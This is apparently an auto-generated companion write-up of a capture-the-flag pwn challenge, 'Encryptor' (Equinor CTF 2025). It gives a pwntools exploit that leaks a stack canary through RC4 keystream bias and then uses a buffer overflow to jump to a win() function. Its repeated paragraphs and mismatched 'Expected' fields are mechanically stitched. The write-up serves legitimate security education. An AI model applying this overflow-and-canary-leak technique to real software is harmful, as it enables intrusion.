@@ -1,0 +1,224 @@
+# Encryptor
+
+> Companion write-up derived from a structured playbook.
+> Technique ID: `TECH-540E0A51404DE81B`
+> Repository: ept-team/equinor-ctf-2025
+> Original path: writeups/pwn/Encryptor/Iku-toppene/README.md
+> Source: https://github.com/ept-team/equinor-ctf-2025/blob/98ff144e0fb6b99be4d85ddb6eaa17aa6a81568d/writeups/pwn/Encryptor/Iku-toppene/README.md
+> License: not stated
+> Validation: unverified
+> Verification: imported
+> Category: binary_exploitation
+
+**Category:** `binary_exploitation`
+**Subcategory:** `buffer_overflow`
+**Platform:** Equinor CTF 2025
+**Difficulty:** 
+
+## Description
+
+In this CTF challenge we are given a binary named encryptor which presents us with an encryption service: Inspecting the binary's security mechanisms, we can see everything is enabled: Though, the program does leak the address to the win() function.
+
+## Concept
+
+In this CTF challenge we are given a binary named encryptor which presents us with an encryption service: Inspecting the binary's security mechanisms, we can see everything is enabled: Though, the program does leak the address to the win() function.
+
+## Objective
+
+Reproduce the documented solution for Encryptor and recover the flag.
+
+## Validation Notes
+
+Extracted from a public write-up; not independently reproduced or executed in a challenge environment.
+
+## Indicators
+
+- Challenge overview
+- Challenge overview (command 2)
+- Reverse engineering
+- Reverse engineering (command 2)
+
+## Tools
+
+python, pwntools
+
+## Phases
+
+### analysis: Challenge overview
+
+In this CTF challenge we are given a binary named encryptor which presents us with an encryption service: Inspecting the binary's security mechanisms, we can see everything is enabled: Though, the program does leak the address to the win() function.
+
+Documented artifact:
+Welcome to the EPT encryptor!
+Please behave yourself, and remember to stay away from a certain function at 0x55667a4c54f0!
+1. Encrypt a message
+2. Reset the key and encrypt again
+3. Change offset
+4. Exit
+>
+
+**Expected:** Grab your resident cryptographer and try our shiny new "Encryption-As-A-Service"!
+
+ncat --ssl encryptor-pwn.ept.gg 1337
+
+### analysis: Challenge overview (command 2)
+
+In this CTF challenge we are given a binary named encryptor which presents us with an encryption service: Inspecting the binary's security mechanisms, we can see everything is enabled: Though, the program does leak the address to the win() function.
+
+Documented artifact:
+Arch:     amd64-64-little
+RELRO:    Full RELRO
+Stack:    Canary found
+NX:       NX enabled
+PIE:      PIE enabled
+
+**Expected:** Grab your resident cryptographer and try our shiny new "Encryption-As-A-Service"!
+
+ncat --ssl encryptor-pwn.ept.gg 1337
+
+### analysis: Reverse engineering
+
+By picking choice 1 in the menu, we can encrypt a message of our choice: The program uses fgets() to read 242 bytes of user input. The input is encrypted with RC4, the ciphertext is printed, before the encryption key is reset. Notably, the program reads 242 bytes (241 bytes + null terminator) when the buffer is only 240 bytes: This allows us to overwrite one byte after our input buffer. The byte located here is the offset local_18 which is used by the RC4() function to determine the start-offset
+
+```c
+if (menu_choice == 1) {
+    printf("Enter string to encrypt\n> ");
+    fgets(local_108,242,stdin);
+    RC4(key,local_108 + local_18,local_1f8,local_108 + local_18);
+    puts_hex(local_1f8);
+    resetKey();
+}
+```
+
+### analysis: Reverse engineering (command 2)
+
+By picking choice 1 in the menu, we can encrypt a message of our choice: The program uses fgets() to read 242 bytes of user input. The input is encrypted with RC4, the ciphertext is printed, before the encryption key is reset. Notably, the program reads 242 bytes (241 bytes + null terminator) when the buffer is only 240 bytes: This allows us to overwrite one byte after our input buffer. The byte located here is the offset local_18 which is used by the RC4() function to determine the start-offset
+
+```c
+uchar local_1f8 [240];
+char local_108 [240];
+```
+
+### analysis: Reverse engineering (command 3)
+
+By picking choice 1 in the menu, we can encrypt a message of our choice: The program uses fgets() to read 242 bytes of user input. The input is encrypted with RC4, the ciphertext is printed, before the encryption key is reset. Notably, the program reads 242 bytes (241 bytes + null terminator) when the buffer is only 240 bytes: This allows us to overwrite one byte after our input buffer. The byte located here is the offset local_18 which is used by the RC4() function to determine the start-offset
+
+Documented artifact:
+> 3
+Sorry, offset function disabled due to abuse!
+
+### analysis: RC4 one-byte bias
+
+With an ability to encrypt the stack canary, the focus shifts towards cryptographic attacks. RC4 is an stream-cipher which isn't really used anymore, primarily because the keystream generated by RC4 is biased, making it vulnerable to "distinguishing attacks". According to Wikipedia, the second output byte of the cipher was biased toward zero with probability 1/128 (instead of 1/256). Since the ciphertext is generated by XORing the plaintext and keystream: $$ \large C = P \oplus K $$ And the 2nd
+
+```python
+from pwn import *
+from collections import Counter
+
+p = process("./encryptor")
+
+p.recvuntil(b"at ")
+win = int(p.recvline().strip()[2:-1], 16)
+print("Win:", hex(win))
+
+def encrypt(string):
+    p.recvuntil(b"> ")
+    p.sendline(b"1")
+    p.recvuntil(b"> ")
+    p.sendline(string)
+    p.recvuntil(b"Encrypted: ")
+    return p.recvline().strip()
+
+def reset_key():
+    p.recvuntil(b"> ")
+    p.sendline(b"2")
+    p.recvuntil(b"Encrypted: ")
+    return p.recvline().strip()
+
+def recover_canary_byte(i):
+    encrypt(b"\x00"*240 + p8((0xF7 + i)))
+    cnt = Counter()
+    for _ in range(6000):
+        ct_line = reset_key()
+        b = int(ct_line[2:4],16)
+        cnt[b] += 1
+    print(f"Recovered canary byte: {hex(cnt.most_common(1)[0][0])}")
+    return cnt.most_common(1)[0][0]
+
+canary = b"\x00" + bytes(recover_canary_byte(i) for i in range(1,8))
+print(f"canary = <REDACTED_FLAG>")
+```
+
+**Expected:** output byte of the cipher was biased toward zero with probability 1/128 (instead of 1/256).
+
+### analysis: RC4 one-byte bias (command 2)
+
+With an ability to encrypt the stack canary, the focus shifts towards cryptographic attacks. RC4 is an stream-cipher which isn't really used anymore, primarily because the keystream generated by RC4 is biased, making it vulnerable to "distinguishing attacks". According to Wikipedia, the second output byte of the cipher was biased toward zero with probability 1/128 (instead of 1/256). Since the ciphertext is generated by XORing the plaintext and keystream: $$ \large C = P \oplus K $$ And the 2nd
+
+Documented artifact:
+Win: 0x5cd7721b24f0
+Recovered canary byte: 0x33
+Recovered canary byte: 0x4d
+Recovered canary byte: 0xda
+Recovered canary byte: 0x28
+Recovered canary byte: 0xb0
+Recovered canary byte: 0x4f
+Recovered canary byte: 0xd
+canary = 0x0d4fb028da4d3300
+
+**Expected:** output byte of the cipher was biased toward zero with probability 1/128 (instead of 1/256).
+
+### analysis: ret2win
+
+With the canary leaked, we can perform a buffer overflow and avoid stack smashing. The program has a secret menu option 1337: Here, the program reads in 288 bytes into the 240 byte buffer. This allows us to execute a ropchain to jump to the address of the win function, which is leaked on program startup: Since we must collect many ciphertext samples from the program for the distinguishing attack, the program runs for a long time against the remote due to a lot of extra overhead.
+
+```c
+if (menu_choice == 1337) {
+    printf("Leaving already? Enter feedback:\n> ");
+    pcVar1 = fgets(local_108,288,stdin);
+}
+```
+
+### analysis: ret2win (command 2)
+
+With the canary leaked, we can perform a buffer overflow and avoid stack smashing. The program has a secret menu option 1337: Here, the program reads in 288 bytes into the 240 byte buffer. This allows us to execute a ropchain to jump to the address of the win function, which is leaked on program startup: Since we must collect many ciphertext samples from the program for the distinguishing attack, the program runs for a long time against the remote due to a lot of extra overhead.
+
+```python
+payload  = b""
+payload += b"A"*248  # Overwrite input buffer + offset
+payload += canary    # Write canary to avoid stack smashing
+payload += b"B"*8    # Overwrite saved RBP
+payload += p64(win)  # Set instruction pointer (rip) to the address of win()
+
+p.recvuntil(b"> ")
+p.sendline(b"1337")
+p.recvuntil(b"> ")
+p.sendline(payload)
+p.interactive()
+```
+
+### analysis: ret2win (command 3)
+
+With the canary leaked, we can perform a buffer overflow and avoid stack smashing. The program has a secret menu option 1337: Here, the program reads in 288 bytes into the 240 byte buffer. This allows us to execute a ropchain to jump to the address of the win function, which is leaked on program startup: Since we must collect many ciphertext samples from the program for the distinguishing attack, the program runs for a long time against the remote due to a lot of extra overhead.
+
+Documented artifact:
+Win: 0x570eb47344f0
+Recovered canary byte: 0x2c
+Recovered canary byte: 0x66
+Recovered canary byte: 0xd0
+Recovered canary byte: 0x2d
+Recovered canary byte: 0x72
+Recovered canary byte: 0x71
+Recovered canary byte: 0x78
+canary = 0x7871722dd0662c00
+<REDACTED_FLAG>
+
+## Source
+
+- Repository: `ept-team/equinor-ctf-2025`
+- Path: `writeups/pwn/Encryptor/Iku-toppene/README.md`
+- Commit: `98ff144e0fb6b99be4d85ddb6eaa17aa6a81568d`
+- URL: https://github.com/ept-team/equinor-ctf-2025/blob/98ff144e0fb6b99be4d85ddb6eaa17aa6a81568d/writeups/pwn/Encryptor/Iku-toppene/README.md
+
+This companion is a derived methodology document, not a copy of the
+original article. See the source URL for the author's full text.
